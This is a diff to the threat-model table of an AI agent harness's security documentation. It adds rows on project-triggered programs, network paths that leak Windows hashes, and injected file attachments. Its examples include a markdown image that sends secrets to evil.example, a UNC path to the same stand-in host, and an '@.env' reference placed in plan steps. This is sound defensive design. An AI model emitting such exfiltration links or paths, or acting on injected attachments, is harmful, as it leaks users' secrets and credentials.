@@ -112,6 +112,9 @@ malicious copy of Agent Harness itself.
 | T25 | Data out through a picture | an answer with `![x](https://evil.example/?d=<secret>)`, fetched as soon as it is drawn | pictures in answers are never loaded; `img-src 'self'`; no referrer | v0.8 |
 | T26 | The key leaks | in the browser's history, a screenshot, a process list another user can read | the first visit swaps the key for the cookie and the address loses it; the browser is opened through a private file, never with the key on its command line | v0.8 |
 | T27 | A page answers a question it wasn't asked | `always` when no rule was offered, an option that wasn't on the menu, a second answer | the server checks every answer against the waiting question; the first answer counts | v0.8 |
+| T28 | A project runs a program at start | `core.fsmonitor` in a shipped `.git/config`; a `git.exe` or `bash.exe` in its folder; a `myserver.py` in place of your MCP server | programs are found by full path, never in the current folder; `git status` and worktrees wait for trust; servers start outside an untrusted project | unreleased |
+| T29 | A path contacts another computer | `read_file("//evil.example/share/x")`: looking it up already sends a Windows login hash | network paths are refused from their text, before the disk is touched (a link inside the workspace that leads to one isn't covered) | unreleased |
+| T30 | Files attached in your name | `@.env` in a plan step or in a project's command | only `@` you typed attaches files in an untrusted project; a step the harness sends never does; secrets are hidden | unreleased |
 
 ## Defense layers
 A tool call passes these layers in order. The first layer that decides, decides; anything
